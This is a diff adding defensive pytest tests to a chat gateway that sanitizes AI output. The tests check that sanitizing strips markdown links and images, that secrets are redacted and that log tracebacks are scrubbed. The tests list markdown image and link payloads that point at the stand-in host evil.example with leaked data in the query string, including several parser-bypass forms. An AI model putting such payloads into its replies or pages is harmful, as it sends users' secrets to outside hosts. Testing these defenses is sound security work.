@@ -24,7 +24,13 @@ from pi_chat_gateway.config import (
     write_private_file,
 )
 from pi_chat_gateway.identity import Authorizer, Pairing, PairResult, Sender, hash_code
-from pi_chat_gateway.logs import RedactingFilter, open_private_log, scrub
+from pi_chat_gateway.logs import (
+    LOG_FORMAT,
+    RedactingFilter,
+    ScrubbingFormatter,
+    open_private_log,
+    scrub,
+)
 from pi_chat_gateway.render.cards import approval_cards, request_text, turn_card
 from pi_chat_gateway.render.text import REDACTED, Redactor, sanitize, split_markdown, utf8_len
 from pi_chat_gateway.render.view import TurnView
@@ -365,6 +371,100 @@ def test_links_and_images_are_not_fetchable():
     assert "the docs (`https://evil.example/?q=SECRET`)" in out
 
 
+SECRET = "SECRET-VALUE-0123456789"
+T = Texts("zh")
+_EVIL = "https://evil.example/p.png?d=SECRET"
+_BYPASSES = [
+    f"\\`![x]({_EVIL})\\`",  # escaped backticks: no code span
+    f"```a`b\n![x]({_EVIL})\n```",  # a backtick in the info string: not a fence
+    f"Use `x\n\n![x]({_EVIL})\n\nand `y",  # a code span does not cross a blank line
+    "![x][r]\n\n[r]: //evil.example/p.png",  # reference forms, a URL with no scheme
+    "[docs]( //evil.example/ )",
+    "[docs](//evil.example/)",
+    "[a]\n\n[a]: https://evil.example",
+    "[a](<https://evil.example/x y>)",
+    "![a](https://evil.example/x 'title')",
+    "[![i](https://evil.example/a)](https://evil.example/b)",
+    "see [wiki](https://en.wikipedia.org/wiki/Foo_(bar)) ok",
+    "<img src=x> and <https://evil.example>",
+    "  <div>\n\n![x](https://evil.example/a)\n</div>",
+]
+
+
+def _live_tokens(text: str) -> list[str]:
+    """What a CommonMark renderer would make live in *text* (links, images, HTML)."""
+    from markdown_it import MarkdownIt
+
+    found = []
+    for token in MarkdownIt("commonmark").parse(text):
+        if token.type == "html_block":
+            found.append(token.type)
+        found += [
+            c.type for c in token.children or () if c.type in ("link_open", "image", "html_inline")
+        ]
+    return found
+
+
+@pytest.mark.parametrize("text", _BYPASSES)
+def test_no_renderer_finds_a_link_or_an_image(text: str):
+    """The forms that got past the regular expressions (review of PR 158, finding 2)."""
+    assert _live_tokens(sanitize(text)) == []
+
+
+def test_bare_urls_and_mentions_of_other_platforms_are_text():
+    out = sanitize("_https://evil.example/x_ and www.evil.example/y <@U123> <#C1|g> <!channel>")
+    assert "`www.evil.example/y`" in out and "_`https://evil.example/x" in out
+    assert "<@" not in out and "<#" not in out and "<!" not in out
+
+
+def test_a_card_in_progress_cut_inside_a_code_block_shows_no_image():
+    """The cut drops the opening fence: what was code is prose from there on (finding 2 D)."""
+    code = "\n".join(f"line {i}" for i in range(400))
+    view = TurnView()
+    view.text_parts.append(f"intro\n```md\n{code}\n![x]({_EVIL})\n```\nend")
+    for max_bytes in (800, 1000, 1200, 2000):
+        card, _ = turn_card(view, T, redact=Redactor(), show_thinking=False, max_bytes=max_bytes)
+        assert _live_tokens("\n\n".join(card.blocks)) == [], max_bytes
+
+
+def test_brackets_cost_little():
+    import time
+
+    for text in ("[" * 32000, "[a](" * 8000, "`" * 3000 + "x", "<" * 32000):
+        start = time.perf_counter()
+        sanitize(text)
+        assert time.perf_counter() - start < 1.0, text[:8]
+
+
+def test_the_summary_follows_the_rules_of_the_body():
+    """The line of the chat list and of a push (finding 4)."""
+    view = TurnView()
+    view.text_parts.append(
+        f"{SECRET} is the key. [click](https://evil.example/?d=1) <at id=all></at>"
+    )
+    card, _ = turn_card(view, T, redact=Redactor([SECRET]), show_thinking=False)
+    assert SECRET not in card.summary and "](" not in card.summary and "<at" not in card.summary
+    view.text_parts[:] = ["<!channel> key is sk-abcdefghijklmnopqrstuvwxyz0123"]
+    card, _ = turn_card(view, T, redact=Redactor([SECRET]), show_thinking=False)
+    assert "sk-abc" not in card.summary and "<!" not in card.summary
+
+
+def test_a_card_in_progress_holds_back_the_start_of_a_secret():
+    """A token comes over several deltas; the exact match sees whole values only (finding 4)."""
+    redact = Redactor([SECRET])
+    view = TurnView()
+    shown: list[str] = []
+    for delta in ("key is ", SECRET[:11], SECRET[11:], " done"):
+        view.text_parts.append(delta)
+        card, _ = turn_card(view, T, redact=redact, show_thinking=False)
+        shown.append("\n".join(card.blocks) + "\n" + card.summary)
+    for text in shown:
+        assert SECRET[:4] not in text, text
+    assert redact.hold_back("key is sk-abc") == "key is "
+    assert redact.hold_back("key is SEC") == "key is SEC", "three characters may show"
+    assert redact.hold_back("plain text") == "plain text"
+
+
 def test_platform_tags_are_shown_as_text():
     out = sanitize('<at id=all></at> hi <font color="red">x</font>')
     assert "<at" not in out and "<font" not in out
@@ -552,6 +652,19 @@ def test_the_log_filter_rewrites_formatted_records():
 
 
 @pytest.mark.skipif(sys.platform == "win32", reason="POSIX file modes")
+def test_a_traceback_in_the_log_is_scrubbed_too():
+    """The filter sees the message; the traceback comes after it (review of PR 158, 15)."""
+    import logging
+
+    formatter = ScrubbingFormatter(LOG_FORMAT, Redactor([SECRET]))
+    try:
+        raise RuntimeError(f"auth failed for app_secret={SECRET} and ticket=abc123def456")
+    except RuntimeError:
+        record = logging.LogRecord("x", logging.ERROR, __file__, 1, "failed", None, sys.exc_info())
+    line = formatter.format(record)
+    assert "Traceback" in line and SECRET not in line and "abc123def456" not in line
+
+
 def test_the_log_file_is_private_even_when_it_was_not(tmp_path: Path):
     path = tmp_path / "chat" / "logs" / "gateway.log"
     path.parent.mkdir(parents=True)
